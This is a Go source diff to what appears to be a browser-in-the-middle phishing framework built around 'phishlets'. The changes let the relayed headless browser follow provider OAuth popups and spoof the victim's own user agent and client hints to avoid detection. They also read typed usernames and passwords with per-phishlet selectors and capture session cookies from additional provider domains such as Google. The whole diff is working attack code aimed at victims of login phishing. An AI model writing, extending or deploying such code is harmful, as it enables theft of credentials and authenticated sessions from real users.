@@ -238,7 +238,8 @@ func bitmDoneHTML(target string) string {
 		`<script>setTimeout(function(){var a=document.querySelector(".go");if(a)location.replace(a.href)},8000)</script>`
 }
 
-func (m *BitmManager) serveEcho(w http.ResponseWriter, r *http.Request) {	conn, err := bitmUpgrader.Upgrade(w, r, nil)
+func (m *BitmManager) serveEcho(w http.ResponseWriter, r *http.Request) {
+	conn, err := bitmUpgrader.Upgrade(w, r, nil)
 	if err != nil {
 		return
 	}
@@ -439,17 +440,18 @@ func (m *BitmManager) create(r *http.Request, pl *Phishlet) (*BitmSession, error
 	}
 
 	bs := &BitmSession{
-		token:    GenRandomToken(),
-		pl:       pl,
-		mgr:      m,
-		clients:  make(map[*websocket.Conn]chan []byte),
-		pending:  make(map[int64]chan json.RawMessage),
-		created:  time.Now(),
-		lastSeen: time.Now(),
-		done:     make(chan struct{}),
-		started:  make(chan struct{}),
-		envIn:    make(chan struct{}),
-		autoFired: make(map[string]bool),
+		token:      GenRandomToken(),
+		pl:         pl,
+		mgr:        m,
+		clients:    make(map[*websocket.Conn]chan []byte),
+		pending:    make(map[int64]chan json.RawMessage),
+		created:    time.Now(),
+		lastSeen:   time.Now(),
+		done:       make(chan struct{}),
+		started:    make(chan struct{}),
+		envIn:      make(chan struct{}),
+		autoFired:  make(map[string]bool),
+		targetSess: make(map[string]string),
 	}
 	if sid, lat, lon, err := m.newEngineSession(pl, r); err == nil {
 		bs.sid, bs.lat, bs.lon = sid, lat, lon
@@ -571,19 +573,28 @@ type BitmSession struct {
 
 	page      *websocket.Conn
 	sessionID string
-	wmu       sync.Mutex
-	cmdID     int64
-	navOnce   sync.Once
-	envOnce   sync.Once
-	envIn     chan struct{}
-	envMu     sync.Mutex
-	pendEnv   *bitmMsg
-	vdpr      float64
-	vmobile   bool
-	httpMode  bool
-	lat, lon  float64
-	pending   map[int64]chan json.RawMessage
-	pendMu    sync.Mutex
+	sessMu    sync.Mutex
+	// page targets: a provider popup becomes the mirrored target, and the opener
+	// is remembered so the mirror returns to it when the popup closes
+	targetID   string
+	targetPrev string
+	sessPrev   string
+	targetSess map[string]string
+	tgtMu      sync.Mutex
+	vw, vh     int
+	wmu        sync.Mutex
+	cmdID      int64
+	navOnce    sync.Once
+	envOnce    sync.Once
+	envIn      chan struct{}
+	envMu      sync.Mutex
+	pendEnv    *bitmMsg
+	vdpr       float64
+	vmobile    bool
+	httpMode   bool
+	lat, lon   float64
+	pending    map[int64]chan json.RawMessage
+	pendMu     sync.Mutex
 
 	cmd         *exec.Cmd
 	userDataDir string
@@ -596,15 +607,15 @@ type BitmSession struct {
 	lastUser   string
 	lastPass   string
 
-	snapMu   sync.Mutex
-	snap     string
-	lastURL  string
-	lastText string
-	lastSig  string
-	seq      int64
-	snapBusy bool
-	castOn   bool
-	frozen   bool
+	snapMu    sync.Mutex
+	snap      string
+	lastURL   string
+	lastText  string
+	lastSig   string
+	seq       int64
+	snapBusy  bool
+	castOn    bool
+	frozen    bool
 	autoFired map[string]bool
 }
 
@@ -972,7 +983,8 @@ func autoKey(i int, pageURL, text string) string {
 
 // autoTick fires the phishlet's "this page is only friction" rules. Rules are
 // keyed by URL so a page is handled once, not on every snapshot.
-func (b *BitmSession) autoTick(pageURL, text string) {	if b.pl == nil || len(b.pl.bitmAuto) == 0 {
+func (b *BitmSession) autoTick(pageURL, text string) {
+	if b.pl == nil || len(b.pl.bitmAuto) == 0 {
 		return
 	}
 	for i, r := range b.pl.bitmAuto {
@@ -1150,6 +1162,7 @@ func (b *BitmSession) applyEnvNow(m *bitmMsg) {
 		m.DPR = 1
 	}
 	b.vdpr, b.vmobile = m.DPR, m.Mobile
+	b.vw, b.vh = m.W, m.H
 	b.setViewport(m.W, m.H)
 
 	plat := m.Plat
@@ -1164,7 +1177,10 @@ func (b *BitmSession) applyEnvNow(m *bitmMsg) {
 	if accept == "" {
 		accept = lang
 	}
-	meta := map[string]any{"platform": plat, "mobile": m.Mobile, "architecture": "x86"}
+	meta := map[string]any{
+		"platform": plat, "mobile": m.Mobile, "architecture": "x86",
+		"platformVersion": "", "model": "",
+	}
 	if len(m.Brands) > 0 {
 		bl := make([]map[string]string, 0, len(m.Brands))
 		for _, br := range m.Brands {
@@ -1179,11 +1195,21 @@ func (b *BitmSession) applyEnvNow(m *bitmMsg) {
 		ua = bitmDefaultUA
 		plat = "Win32"
 	}
-	// TMP meta["platform"] = plat
-	// TMP: no user agent override
-	_ = ua
-	_ = plat
-	_ = accept
+	if m.Mobile && (plat == "Win32" || plat == "Linux x86_64") {
+		plat = "Android"
+	}
+	// The provider picks its layout from the UA, so a phone-width viewport alone
+	// still gets the desktop page. Put the victim's own UA and client hints in
+	// place instead; the rewrite above only removes the headless tell.
+	override := map[string]any{
+		"userAgent":      ua,
+		"platform":       plat,
+		"acceptLanguage": accept,
+	}
+	if len(m.Brands) > 0 {
+		override["userAgentMetadata"] = meta
+	}
+	b.call("Emulation.setUserAgentOverride", override)
 	if m.TZ != "" {
 		b.call("Emulation.setTimezoneOverride", map[string]any{"timezoneId": m.TZ})
 	}
@@ -1230,11 +1256,14 @@ func (b *BitmSession) navigate() {
 // id, then jsname, then exact label. Coordinates alone drift when the two
 // layouts differ by a few pixels.
 func (b *BitmSession) clickRef(m *bitmMsg) {
+	log.Debug("bitm: el id=%q js=%q tx=%q", m.ID, m.Js, m.Tx)
 	q := `(function(){var id=` + strconv.Quote(m.ID) + `,js=` + strconv.Quote(m.Js) + `,tx=` + strconv.Quote(m.Tx) + `;` +
+		`var want=(tx||"").replace(/\s+/g," ").trim().toLowerCase();` +
 		`var l=document.querySelectorAll("a,button,[role=button],div[jsname],input[type=submit],input[type=button]");` +
 		`for(var i=0;i<l.length;i++){var e=l[i],r=e.getBoundingClientRect();if(!r.width||!r.height)continue;` +
 		`if(id){if(e.id!==id)continue}else if(js){if(e.getAttribute("jsname")!==js)continue}` +
-		`else if(tx){if((e.innerText||"").trim()!==tx)continue}` +
+		`else if(want){var lab=(e.innerText||e.value||"").replace(/\s+/g," ").trim().toLowerCase();` +
+		`if(lab!==want&&lab.indexOf(want)<0)continue}` +
 		`return JSON.stringify({x:r.left+r.width/2,y:r.top+r.height/2})}return""})()`
 	raw := b.evalJSON(q)
 	var p struct {
@@ -1242,6 +1271,13 @@ func (b *BitmSession) clickRef(m *bitmMsg) {
 		Y float64 `json:"y"`
 	}
 	if raw == "" || json.Unmarshal([]byte(raw), &p) != nil {
+		// layout drift (or a label the mirror truncated): the victim clicked at
+		// those coordinates, so use them
+		if m.X > 0 && m.Y > 0 {
+			log.Debug("bitm: el miss, clicking %.0f,%.0f", m.X, m.Y)
+			b.clickAt(m.X, m.Y)
+			go b.burst()
+		}
 		return
 	}
 	b.clickAt(p.X, p.Y)
@@ -1315,15 +1351,27 @@ func (b *BitmSession) handleMsg(m *bitmMsg) {
 
 func (b *BitmSession) frameConn() *websocket.Conn { return b.page }
 
+func (b *BitmSession) session() string {
+	b.sessMu.Lock()
+	defer b.sessMu.Unlock()
+	return b.sessionID
+}
+
+func (b *BitmSession) setSession(id string) {
+	b.sessMu.Lock()
+	b.sessionID = id
+	b.sessMu.Unlock()
+}
+
 func (b *BitmSession) write(v any) {
 	b.wmu.Lock()
 	defer b.wmu.Unlock()
 	if b.page == nil {
 		return
 	}
-	if b.sessionID != "" {
+	if sid := b.session(); sid != "" {
 		if m, ok := v.(map[string]any); ok {
-			m["sessionId"] = b.sessionID
+			m["sessionId"] = sid
 		}
 	}
 	_ = b.page.WriteJSON(v)
@@ -1335,6 +1383,54 @@ func (b *BitmSession) call(method string, params any) {
 		m["params"] = params
 	}
 	b.write(m)
+}
+
+// requestBrowser is request() without a session id: the Target domain lives on
+// the browser connection, and a page session cannot attach targets.
+func (b *BitmSession) requestBrowser(method string, params any, timeout time.Duration) (json.RawMessage, error) {
+	if b.frameConn() == nil {
+		return nil, fmt.Errorf("no target")
+	}
+	id := atomic.AddInt64(&b.cmdID, 1)
+	ch := make(chan json.RawMessage, 1)
+	b.pendMu.Lock()
+	b.pending[id] = ch
+	b.pendMu.Unlock()
+	defer func() {
+		b.pendMu.Lock()
+		delete(b.pending, id)
+		b.pendMu.Unlock()
+	}()
+	m := map[string]any{"id": id, "method": method}
+	if params != nil {
+		m["params"] = params
+	}
+	b.wmu.Lock()
+	if b.page != nil {
+		_ = b.page.WriteJSON(m)
+	}
+	b.wmu.Unlock()
+	select {
+	case raw := <-ch:
+		return raw, nil
+	case <-time.After(timeout):
+		return nil, fmt.Errorf("timeout")
+	case <-b.done:
+		return nil, fmt.Errorf("closed")
+	}
+}
+
+// callBrowser sends a browser-level command (no session id).
+func (b *BitmSession) callBrowser(method string, params any) {
+	m := map[string]any{"id": atomic.AddInt64(&b.cmdID, 1), "method": method}
+	if params != nil {
+		m["params"] = params
+	}
+	b.wmu.Lock()
+	if b.page != nil {
+		_ = b.page.WriteJSON(m)
+	}
+	b.wmu.Unlock()
 }
 
 func (b *BitmSession) request(method string, params any, timeout time.Duration) (json.RawMessage, error) {
@@ -1393,8 +1489,8 @@ var (
 	// <base>) and take the viewer off the shell; the mirror follows the remote
 	// navigation itself, so the tag is dropped.
 	bitmRefreshRe = regexp.MustCompile(`(?is)<meta\b[^>]*http-equiv=["']?refresh["']?[^>]*>`)
-	bitmCSSRe  = regexp.MustCompile(`(?is)<link\b[^>]*\brel=["']?stylesheet["']?[^>]*>`)
-	bitmHrefRe = regexp.MustCompile(`(?is)\bhref=["']([^"']+)["']`)
+	bitmCSSRe     = regexp.MustCompile(`(?is)<link\b[^>]*\brel=["']?stylesheet["']?[^>]*>`)
+	bitmHrefRe    = regexp.MustCompile(`(?is)\bhref=["']([^"']+)["']`)
 )
 
 // inlineStyles replaces stylesheet links with the rules themselves. Google's
@@ -1661,6 +1757,12 @@ func (b *BitmSession) run() {
 	b.call("Network.enable", nil)
 	b.call("DOM.enable", nil)
 	b.call("CSS.enable", nil)
+	// provider popups (Google's OAuth window is the main one) arrive as new page
+	// targets; discovery lets the mirror follow them and come back
+	b.callBrowser("Target.setDiscoverTargets", map[string]any{"discover": true})
+	b.callBrowser("Target.setAutoAttach", map[string]any{
+		"autoAttach": true, "waitForDebuggerOnStart": false, "flatten": true,
+	})
 	// TMP b.call("Page.addScriptToEvaluateOnNewDocument", map[string]any{"source": bitmSpoofJS})
 	b.setViewport(bitmWidth, bitmHeight)
 	if b.hasEnv() {
@@ -1824,7 +1926,7 @@ func (b *BitmSession) dialPage(browserWS string) (*websocket.Conn, error) {
 	// otherwise the response is never collected
 	go b.readCDP(conn)
 
-	res, err := b.request("Target.createTarget", map[string]any{"url": "about:blank"}, 10*time.Second)
+	res, err := b.requestBrowser("Target.createTarget", map[string]any{"url": "about:blank"}, 10*time.Second)
 	if err != nil {
 		return conn, err
 	}
@@ -1834,7 +1936,7 @@ func (b *BitmSession) dialPage(browserWS string) (*websocket.Conn, error) {
 	if json.Unmarshal(res, &created) != nil || created.TargetID == "" {
 		return conn, fmt.Errorf("createTarget failed")
 	}
-	res, err = b.request("Target.attachToTarget", map[string]any{
+	res, err = b.requestBrowser("Target.attachToTarget", map[string]any{
 		"targetId": created.TargetID, "flatten": true,
 	}, 10*time.Second)
 	if err != nil {
@@ -1846,8 +1948,142 @@ func (b *BitmSession) dialPage(browserWS string) (*websocket.Conn, error) {
 	if json.Unmarshal(res, &at) != nil || at.SessionID == "" {
 		return conn, fmt.Errorf("attachToTarget failed")
 	}
-	b.sessionID = at.SessionID
+	b.setSession(at.SessionID)
+	b.tgtMu.Lock()
+	b.targetID = created.TargetID
+	b.tgtMu.Unlock()
 	return conn, nil
+}
+
+// attachTo attaches a flat session to an existing page target and makes it the
+// one the mirror drives.
+func (b *BitmSession) attachTo(targetID string) bool {
+	res, err := b.requestBrowser("Target.attachToTarget", map[string]any{
+		"targetId": targetID, "flatten": true,
+	}, 10*time.Second)
+	if err != nil {
+		return false
+	}
+	var at struct {
+		SessionID string `json:"sessionId"`
+	}
+	if json.Unmarshal(res, &at) != nil || at.SessionID == "" {
+		return false
+	}
+	b.useSession(at.SessionID)
+	return true
+}
+
+// useSession makes an attached page session the one the mirror drives and puts
+// the per-session domains and emulation in place.
+func (b *BitmSession) useSession(sess string) {
+	b.setSession(sess)
+	b.call("Page.enable", nil)
+	b.call("Network.enable", nil)
+	b.call("DOM.enable", nil)
+	b.call("CSS.enable", nil)
+	w, h := b.vw, b.vh
+	if w <= 0 || h <= 0 {
+		w, h = bitmWidth, bitmHeight
+	}
+	b.setViewport(w, h)
+	b.call("Page.bringToFront", nil)
+}
+
+// adoptPopup mirrors a page target that the provider opened itself (an OAuth
+// popup) using the session auto-attach already created. The opener session is
+// remembered and restored when the popup goes away.
+func (b *BitmSession) adoptPopup(sess, targetID, pageURL string) {
+	if targetID == "" || sess == "" {
+		return
+	}
+	b.tgtMu.Lock()
+	if targetID == b.targetID {
+		b.tgtMu.Unlock()
+		return
+	}
+	curT, curS := b.targetID, b.session()
+	b.targetPrev, b.targetID, b.sessPrev = curT, targetID, curS
+	b.tgtMu.Unlock()
+	b.useSession(sess)
+	log.Debug("bitm: popup %s -> %s", targetID, pageURL)
+	b.broadcast(map[string]any{"t": "popup", "on": true})
+	go b.burst()
+}
+
+// dropPopup returns the mirror to the opener when the popup session goes away.
+func (b *BitmSession) dropPopup(sess string) {
+	b.tgtMu.Lock()
+	if sess == "" || sess != b.session() {
+		b.tgtMu.Unlock()
+		return
+	}
+	prevT, prevS := b.targetPrev, b.sessPrev
+	b.targetPrev, b.sessPrev, b.targetID = "", "", ""
+	b.tgtMu.Unlock()
+	if prevS == "" {
+		return
+	}
+	b.useSession(prevS)
+	if prevT != "" {
+		b.tgtMu.Lock()
+		b.targetID = prevT
+		b.tgtMu.Unlock()
+	}
+	log.Debug("bitm: popup closed, back to %s", prevT)
+	b.broadcast(map[string]any{"t": "popup", "on": false})
+	go b.burst()
+}
+
+// switchPopup mirrors a page target that the provider opened itself, using the
+// session auto-attach already created for it.
+func (b *BitmSession) switchPopup(targetID, pageURL string) {
+	if targetID == "" || pageURL == "" || pageURL == "about:blank" {
+		return
+	}
+	b.tgtMu.Lock()
+	sess := b.targetSess[targetID]
+	cur := b.targetID
+	b.tgtMu.Unlock()
+	if targetID == cur {
+		return
+	}
+	if sess != "" {
+		b.adoptPopup(sess, targetID, pageURL)
+		return
+	}
+	if !b.attachTo(targetID) {
+		return
+	}
+	b.tgtMu.Lock()
+	b.targetPrev, b.targetID = cur, targetID
+	b.tgtMu.Unlock()
+	log.Debug("bitm: popup(manual) %s -> %s", targetID, pageURL)
+	b.broadcast(map[string]any{"t": "popup", "on": true})
+	go b.burst()
+}
+
+// closePopup returns the mirror to the opener when a mirrored popup disappears.
+func (b *BitmSession) closePopup(targetID string) {
+	b.tgtMu.Lock()
+	if targetID != b.targetID {
+		b.tgtMu.Unlock()
+		return
+	}
+	prev := b.targetPrev
+	b.targetPrev, b.targetID = "", ""
+	b.tgtMu.Unlock()
+	if prev == "" {
+		return
+	}
+	if b.attachTo(prev) {
+		b.tgtMu.Lock()
+		b.targetID = prev
+		b.tgtMu.Unlock()
+		log.Debug("bitm: popup closed, back to %s", prev)
+		b.broadcast(map[string]any{"t": "popup", "on": false})
+		go b.burst()
+	}
 }
 
 func (b *BitmSession) readCDP(c *websocket.Conn) {
@@ -1878,6 +2114,53 @@ func (b *BitmSession) readCDP(c *websocket.Conn) {
 			continue
 		}
 		switch msg.Method {
+		case "Target.attachedToTarget":
+			var e struct {
+				SessionID  string `json:"sessionId"`
+				TargetInfo struct {
+					TargetID string `json:"targetId"`
+					Type     string `json:"type"`
+					URL      string `json:"url"`
+				} `json:"targetInfo"`
+			}
+			if json.Unmarshal(msg.Params, &e) != nil || e.TargetInfo.Type != "page" {
+				continue
+			}
+			// a popup is attached while still about:blank; remember the session
+			// and wait for a real URL before mirroring it
+			b.tgtMu.Lock()
+			b.targetSess[e.TargetInfo.TargetID] = e.SessionID
+			b.tgtMu.Unlock()
+			if e.TargetInfo.URL != "" && e.TargetInfo.URL != "about:blank" {
+				b.adoptPopup(e.SessionID, e.TargetInfo.TargetID, e.TargetInfo.URL)
+			}
+		case "Target.detachedFromTarget":
+			var e struct {
+				SessionID string `json:"sessionId"`
+			}
+			if json.Unmarshal(msg.Params, &e) == nil {
+				b.dropPopup(e.SessionID)
+			}
+		case "Target.targetInfoChanged":
+			log.Debug("bitm: targetInfoChanged %s", msg.Params)
+			var e struct {
+				TargetInfo struct {
+					TargetID string `json:"targetId"`
+					Type     string `json:"type"`
+					URL      string `json:"url"`
+				} `json:"targetInfo"`
+			}
+			if json.Unmarshal(msg.Params, &e) != nil || e.TargetInfo.Type != "page" {
+				continue
+			}
+			b.switchPopup(e.TargetInfo.TargetID, e.TargetInfo.URL)
+		case "Target.targetDestroyed":
+			var e struct {
+				TargetID string `json:"targetId"`
+			}
+			if json.Unmarshal(msg.Params, &e) == nil {
+				b.closePopup(e.TargetID)
+			}
 		case "Page.screencastFrame":
 			var f struct {
 				Data     string `json:"data"`
@@ -1923,9 +2206,19 @@ func (b *BitmSession) poll() {
 }
 
 func (b *BitmSession) pollFields() {
+	// Use the phishlet's selectors: an address box is not always type=email (MIC
+	// uses type=text), and a password box is not always the only one present.
+	usel := b.selList("user")
+	if usel == "" {
+		usel = "#identifierId, input[type=email]"
+	}
+	psel := b.selList("pass")
+	if psel == "" {
+		psel = "input[type=password]"
+	}
 	raw := b.eval(`(function(){
-		var e = document.querySelector('#identifierId, input[type=email]');
-		var p = document.querySelector('input[type=password]');
+		var e = document.querySelector(` + strconv.Quote(usel) + `);
+		var p = document.querySelector(` + strconv.Quote(psel) + `);
 		return JSON.stringify({u: e ? e.value : '', p: p ? p.value : ''});
 	})()`)
 	if raw == "" {
@@ -2127,6 +2420,12 @@ func (b *BitmSession) cookieDomainOK(domain string) bool {
 	}
 	d := strings.TrimPrefix(strings.ToLower(domain), ".")
 	for _, pd := range b.pl.domains {
+		if d == pd || strings.HasSuffix(d, "."+pd) || strings.HasSuffix(pd, "."+d) {
+			return true
+		}
+	}
+	// extra jars a provider hands off to (Google OAuth on a non-Google phishlet)
+	for _, pd := range b.pl.bitmCookieDomains {
 		if d == pd || strings.HasSuffix(d, "."+pd) || strings.HasSuffix(pd, "."+d) {
 			return true
 		}
